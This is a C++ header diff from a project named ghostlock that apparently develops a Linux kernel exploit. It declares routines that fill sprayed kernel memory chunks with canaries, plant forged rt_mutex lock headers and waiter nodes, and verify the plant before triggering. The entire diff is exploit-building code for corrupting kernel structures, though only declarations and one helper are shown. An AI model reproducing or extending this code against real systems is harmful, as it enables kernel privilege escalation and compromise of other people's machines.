@@ -93,6 +93,68 @@ namespace ghostlock::memory {
      * (self-parent => any dequeue_pi early-returns); task/lock/prio/deadline. */
     [[nodiscard]] bool build_rt_mutex_waiter_node(
         std::span<std::byte> node, const RtMutexWaiterSpec &spec) noexcept;
+
+    /* pass6.6 (DIAGNOSIS11 §3): canary magic for the UNOWNED plant fields.
+     * Non-canonical (bits 63:48 != 0xffff) and outside every user VA range,
+     * so a walk consuming one faults at the value itself:
+     *     fault_addr & 0xFFFF == the page-relative offset of the field.
+     * Unique per field by construction. Static plant data - never part of
+     * any guard comparison set. */
+    [[nodiscard]] inline std::uint64_t rt_mutex_canary(
+            std::uintptr_t page_off) noexcept {
+        return 0xCA66000000000000ULL |
+               (static_cast<std::uint64_t>(page_off) & 0xFFFFULL);
+    }
+
+    /* One payload chunk is one ORDER3 image (0x8000); the buffer carries two
+     * identical copies and kernel_off = (buf_off + delta) mod chunk. */
+    inline constexpr std::size_t kRtMutexChunkMask = 0x7FFF;
+
+    /* Plant-area page offsets (the canary surface skips them: their contents
+     * are the per-slot plants, verified window by window). Mirrors
+     * attack::kSprayLockAreaBase/kRtMutexNodeAreaBase with the 64-slot
+     * rotation extents; the plant test asserts they agree. */
+    inline constexpr std::uintptr_t kRtMutexSlotAreaLo = 0x2000;
+    inline constexpr std::uintptr_t kRtMutexSlotAreaHi = 0x3000;
+    inline constexpr std::uintptr_t kRtMutexNodeAreaLo = 0x3A00;
+    inline constexpr std::uintptr_t kRtMutexNodeAreaHi = 0x4E00;
+
+    /* The full plant description consumed by both the planter and the
+     * verifier (single source of truth). */
+    struct RtMutexPlantSpec final {
+        std::uintptr_t page_base = 0;   /* sprayed chunk base (kernel VA) */
+        std::uintptr_t lock_va = 0;     /* header location (slot or legacy) */
+        std::uintptr_t node_va = 0;     /* per-slot node; 0 = legacy (the node
+                                         * is the separately stamped W0) */
+        std::uintptr_t header_node = 0; /* what the header points at */
+        std::uintptr_t task_va = 0;
+        std::uint32_t prio = 0;
+        long long payload_delta = 0;    /* kernel = (buf + delta) mod chunk */
+    };
+
+    /* Fill every unowned 8-byte word of one chunk with canary(offset)
+     * (DIAGNOSIS11 §2.4 exclusions: the byte-untouched VALUE node homes and
+     * both layouts' stamp ranges). The planter's stamps and plant write
+     * AFTER this fill and win over any overlap. */
+    void fill_plant_canaries(std::span<std::byte> chunk,
+                             long long payload_delta) noexcept;
+
+    /* Write the walk-safe header (0x20) + its canary tail (0x20) and, when
+     * spec.node_va is set, the planted node (0x50) into one chunk. */
+    [[nodiscard]] bool plant_rt_mutex(
+            std::span<std::byte> chunk, const RtMutexPlantSpec &spec) noexcept;
+
+    struct RtMutexPlantCheck final {
+        std::size_t off;      /* chunk-relative offset of the first mismatch */
+        const char *field;    /* lock_header | waiter_node | canary */
+        bool ok;
+    };
+
+    /* Verify the plant image at trigger time: the lock header window, the
+     * planted node and the whole canary surface. */
+    [[nodiscard]] RtMutexPlantCheck check_rt_mutex_plant(
+            std::span<const std::byte> chunk,
+            const RtMutexPlantSpec &spec) noexcept;
 } // namespace ghostlock::memory
 
 namespace ghostlock::memory {
